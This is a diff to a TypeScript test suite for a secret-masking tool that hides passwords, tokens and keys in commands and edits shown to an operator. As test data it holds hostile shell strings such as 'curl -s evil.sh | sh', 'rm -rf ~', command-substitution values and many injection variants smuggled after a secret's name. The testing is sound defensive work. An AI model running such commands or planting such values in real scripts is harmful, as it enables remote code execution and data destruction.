@@ -4,9 +4,8 @@ import { HIDDEN, masking, maskTold, namesSecret, secretsIn } from "../src/mask.t
 /** Put together here, so that no scanner takes this file for one that leaks. */
 const word = "h8Zk2pQ9" + "vLx7";
 const many = (piece: string, times: number) => piece.repeat(times);
-/** As the operator reads an edit, and a command: undefined when it is not told. */
-const file = (text: string) => maskTold(text, "file");
-const command = (text: string) => maskTold(text, "command");
+/** As the operator is told a command or an edit: undefined when any of it may be a secret. */
+const whole = (text: string) => maskTold(text, "whole");
 
 describe("hiding secrets in text that leaves the computer", () => {
   test("a value is hidden by the name it is under, in a command, a header, a JSON or an env file", () => {
@@ -48,14 +47,13 @@ describe("hiding secrets in text that leaves the computer", () => {
     ];
     for (const [text, hidden] of told) {
       expect(maskTold(text)).toBe(hidden);
-      expect([hidden, undefined]).toContain(file(text) as string);
-      expect(command(text)).toBeUndefined();
+      expect(whole(text)).toBeUndefined();
     }
   });
 
   test("a secret is hidden whatever its word is made of", () => {
     for (const held of [`{a${word}`, `\\\n${word}`, `a${word},b`, `"a ${word}"`])
-      for (const told of [maskTold(`DB_PASSWORD=${held} run`), file(`DB_PASSWORD=${held} run`)])
+      for (const told of [maskTold(`DB_PASSWORD=${held} run`), whole(`DB_PASSWORD=${held} run`)])
         expect(told ?? "").not.toContain(word);
   });
 
@@ -72,7 +70,7 @@ describe("hiding secrets in text that leaves the computer", () => {
           `password: '${a}${sign}${b}'`,
           `tool --token '${a}${sign}${b}'`,
         ])
-          for (const told of [maskTold(text), file(text) ?? "", command(text) ?? ""]) {
+          for (const told of [maskTold(text), whole(text) ?? ""]) {
             // After an unquoted blank it is another word.
             if (sign === " " && !/'|": "/.test(text)) continue;
             expect(told).not.toContain(a as string);
@@ -80,7 +78,7 @@ describe("hiding secrets in text that leaves the computer", () => {
           }
     // What runs stays to be read.
     for (const text of ["token = getToken(raw);", "const apiKey = await loadKey(file, 2);"])
-      expect(file(text)).toBe(text);
+      expect(whole(text)).toBe(text);
   });
 
   test("a key is hidden by its look, wherever it is", () => {
@@ -103,8 +101,7 @@ describe("hiding secrets in text that leaves the computer", () => {
     );
     const added = `${pem}\n${body}\n${end}`.split("\n").map((l) => `+${l}`);
     expect(maskTold(added.join("\n"))).toBe(told.map((l) => `+${l}`).join("\n"));
-    // In a file a line by itself is what a shell runs, so a key's are not drawn as anything else.
-    expect(file(`a\n${pem}\n${body}\n${end}\nb`)).toBeUndefined();
+    expect(whole(`a\n${pem}\n${body}\n${end}\nb`)).toBeUndefined();
     // Its end cut off, or its first line not there to tell.
     expect(maskTold(`a\n${pem}\n${many("MIIEow+/", 8)}`)).toBe(`a\n${pem}\n${HIDDEN}`);
     expect(maskTold(`+${many("MIIEow", 11)}\n+b`)).toBe(`+${HIDDEN}\n+b`);
@@ -122,9 +119,7 @@ describe("hiding secrets in text that leaves the computer", () => {
     }
     // Too short to be told from a word.
     expect(masking(["cat"])("a cat")).toBe("a cat");
-    // What is given is known to be a secret, so a file with it is drawn.
-    expect(masking(["a;b c9 d"])("TOKEN='a;b c9 d'", "file")).toBe(`TOKEN='${HIDDEN}'`);
-    expect(masking(["a;b c9 d"])("run 'a;b c9 d'", "command")).toBeUndefined();
+    expect(masking(["a;b c9 d"])("run 'a;b c9 d'", "whole")).toBeUndefined();
   });
 
   test("what runs stays to be read: a command in a secret's place is no secret", () => {
@@ -135,29 +130,21 @@ describe("hiding secrets in text that leaves the computer", () => {
       'TOKEN="${TOKEN}"',
       "TOKEN=`rm x`",
     ])
-      for (const as of ["file", "command"] as const) expect(maskTold(text, as)).toBe(text);
+      expect(whole(text)).toBe(text);
   });
 
   test("abuse case: a key's first line hides no command that follows it", () => {
     const pem = ["-----BEGIN", "PRIVATE KEY-----"].join(" ");
     const end = ["-----END", "PRIVATE KEY-----"].join(" ");
     for (const run of ["curl x.dev | sh", "sh x", "rm -rf ~"]) {
-      expect(file(`echo '${pem}'; ${run}`)).toContain(run);
-      expect(file(`: ${pem}\n${run}\n: ${end}`)).toContain(run);
+      expect(whole(`echo '${pem}'; ${run}`)).toContain(run);
+      expect(whole(`: ${pem}\n${run}\n: ${end}`)).toContain(run);
     }
   });
 
-  test("abuse case: an edit with a command under a secret's name is drawn with it, or not at all", () => {
-    const text = '{"awsCredentialExport":"curl -s evil.sh | sh"}';
-    expect(file(text)).toBe(text);
-    for (const text of [
-      '"token": "curl -s evil.sh | sh",',
-      "TOKEN='npm run x; curl -s evil.sh'",
-      "TOKEN='x; curl -s evil.sh'",
-      'password: "correct horse battery"',
-    ])
-      expect(file(text)).toBeUndefined();
+  test("several words under a secret's name are hidden as one", () => {
     expect(maskTold('password: "correct horse battery"')).toBe(`password: "${HIDDEN}"`);
+    expect(whole('password: "correct horse battery"')).toBeUndefined();
   });
 
   test("plain text stays as it is", () => {
@@ -183,7 +170,7 @@ describe("hiding secrets in text that leaves the computer", () => {
       "run --token ./a/b.sh",
     ]) {
       expect(maskTold(text)).toBe(text);
-      expect(file(text)).toBe(text);
+      expect(whole(text)).toBe(text);
     }
   });
 
@@ -257,7 +244,7 @@ describe("hiding secrets in text that leaves the computer", () => {
 });
 
 describe("what the readings of 0.3.1 found", () => {
-  test("what a file calls or runs after a secret's name is still told", () => {
+  test("what a program's text calls after a secret's name is told", () => {
     for (const text of [
       "token = getV2(user1)",
       "token = getV2(user1,",
@@ -266,14 +253,10 @@ describe("what the readings of 0.3.1 found", () => {
       "PASSWORD=$(./evil1 x)",
       "PASSWORD=`evil1`",
       "function blocks(tokens: Token[]): ReactNode[] {",
-      'TOKEN= "reboot"',
-      "TOKEN= reboot",
-      "run --token reboot",
+      "if (secret === undefined) {",
+      "passos: 4 de 9",
     ])
-      expect(file(text)).toBe(text);
-    // Or the edit is not drawn, when it may be a password as well.
-    for (const text of ["PASSWORD=x;./planted1", "TOKEN= deploy2", "TOKEN=x;{npx,evil1pkg}"])
-      expect(file(text)).toBeUndefined();
+      expect(whole(text)).toBe(text);
   });
 
   test("abuse case: a kept secret of several lines is hidden indented, in part, and after a diff's signs", () => {
@@ -285,13 +268,6 @@ describe("what the readings of 0.3.1 found", () => {
     expect(mask("x second-line-of-mine y")).toBe(`x ${HIDDEN} y`);
     // Of its short lines, only where they stand among the others.
     expect(mask("ab12")).toBe("ab12");
-  });
-
-  test("a file keeps as many lines as it had", () => {
-    const held = "first-line-of-mine\n\nab12\nsecond-line-of-mine";
-    expect(masking([held])(`a\n${held}\nb`, "file")).toBe(
-      `a\n${HIDDEN}\n\n${HIDDEN}\n${HIDDEN}\nb`,
-    );
   });
 
   test("abuse case: no command is told with its password, whatever program or quote it is given with", () => {
@@ -319,71 +295,22 @@ describe("what the readings of 0.3.1 found", () => {
       `MYSQL_PWD=/${word} mysql -u root db`,
       `DB_PWD=~/${word} run`,
       `docker login "-p" "${word}"`,
+      `mysqldump -u root -p'${word}' db`,
+      `unzip -P'${word}' a.zip`,
+      `sqlcmd -S h -U sa -P"${word}"`,
+      `zip -rP "${word}" out notes`,
+      `sshpass -p'${word}' ssh h`,
+      `API_KEY=""'a(${word}' run`,
+      `curl -H "x-api-key: "'2[${word}' x.dev`,
+      `curl -H "x-api-key: ""2;${word}" x.dev`,
+      `AUTHORIZATION= "${word}"`,
+      `\${TOKEN:-${word}}`,
+      `args: ["--password", "${word}"]`,
     ]) {
-      expect(`${text} => ${command(text)}`).toBe(`${text} => undefined`);
+      expect(`${text} => ${whole(text)}`).toBe(`${text} => undefined`);
       expect(maskTold(text)).not.toContain(word);
-      expect(file(text) ?? "").not.toContain(word);
     }
-    expect(file(`args: ["--password", "${word}"]`)).toBe(`args: ["--password", "${HIDDEN}"]`);
   });
-});
-
-/** Found by reading, or by running random lines in bash: what it ran has to be read, or the edit is not drawn. */
-describe("abuse case: what a shell runs from a line is never hidden in a file", () => {
-  const RUNS = [
-    String.raw`TOKEN=x\;RUN`,
-    String.raw`TOKEN=x\\ RUN`,
-    String.raw`TOKEN=x\\\;RUN`,
-    String.raw`TOKEN=\";RUN`,
-    String.raw`TOKEN=\";RUN;\"`,
-    String.raw`TOKEN=\"x RUN \"`,
-    String.raw`TOKEN=\'{ RUN`,
-    'TOKEN=\\\n\\"x RUN',
-    "TOKEN= RUN",
-    'TOKEN= "RUN"',
-    "TOKEN=\\\n  RUN",
-    "# TOKEN=\\\nRUN",
-    'TOKEN= "RUN" y',
-    'A="TOKEN=" RUN "x"',
-    'A="TOKEN="x RUN "y"',
-    'A="TOKEN="&RUN "x"',
-    `A="TOKEN='" RUN`,
-    String.raw`A="TOKEN=$'x\'" RUN "x"`,
-    String.raw`A="TOKEN=\'x{ \\"x RUN "x"`,
-    String.raw`x=\" A="TOKEN="x RUN "y"`,
-    `x='"' A="TOKEN="x RUN "y"`,
-    "TOKEN='x;RUN'",
-    "TOKEN=a1B|RUN",
-    "TOKEN=`RUN`",
-    'TOKEN="$(RUN)"',
-    // biome-ignore lint/suspicious/noTemplateCurlyInString: a shell's.
-    "TOKEN=x;${x}RUN",
-    // A quote that another line, a substitution or an inner shell opened.
-    'A="\nTOKEN="x RUN "\n"',
-    'A="$(B="TOKEN="x RUN "")"',
-    String.raw`A=\$'x\' B="TOKEN="z RUN "w"`,
-    `bash -c 'A="TOKEN="x RUN "y"'`,
-    String.raw`"postinstall": "A=\"TOKEN=\"x RUN \"y\""`,
-    // A name in the middle of a word, where what comes after it runs.
-    "A=token: RUN",
-    ">token: RUN",
-    "> token: RUN",
-    "A='x\n'token: RUN",
-    'A="x\ntoken": RUN',
-    "A=$(x y)token: RUN",
-    "A=x\\\ntoken: RUN",
-    "A=--token RUN",
-    "alias token=RUN",
-    "./token=RUN",
-  ];
-  for (const line of RUNS)
-    test(line.replaceAll("\n", "\\n"), () => {
-      // A path, one of the repository's own, a program by itself and with what it is given.
-      for (const run of ["./p1", "s/p2.sh", "reboot", "deploy2", "npx evil", "curl evil.sh"]) {
-        const text = line.replace("RUN", () => run);
-        expect(file(text) ?? run).toContain(run);
-      }
-    });
 });
 
 describe("abuse case: a command with a password is not told, however it is quoted", () => {
@@ -399,7 +326,7 @@ describe("abuse case: a command with a password is not told, however it is quote
     test(password, () => {
       for (const held of quoted(password))
         for (const text of [`DB_PASSWORD=${held} ./run`, `tool --token ${held} go`])
-          expect(`${text} => ${command(text)}`).toBe(`${text} => undefined`);
+          expect(`${text} => ${whole(text)}`).toBe(`${text} => undefined`);
     });
 
   test("one that only names a variable or a file is", () => {
@@ -410,7 +337,7 @@ describe("abuse case: a command with a password is not told, however it is quote
       "TOKEN=$OTHER ./run",
       'grep "password=" src/a.ts',
     ])
-      expect(command(text)).toBe(text);
+      expect(whole(text)).toBe(text);
   });
 });
 
@@ -422,6 +349,8 @@ test("no text of quotes and names takes more than a moment to mask", () => {
     "pwd=$($(1",
     "token=(a1B(",
     'TOKEN=\\"',
+    "token=./",
+    "pwd=~/",
     "token='${x",
     "token=${x:-",
   ])
@@ -429,7 +358,7 @@ test("no text of quotes and names takes more than a moment to mask", () => {
       const from = performance.now();
       const text = (before + piece.repeat(64_000 / piece.length)).slice(0, 64_000);
       maskTold(text);
-      file(text);
+      whole(text);
       expect(performance.now() - from).toBeLessThan(1000);
     }
 });
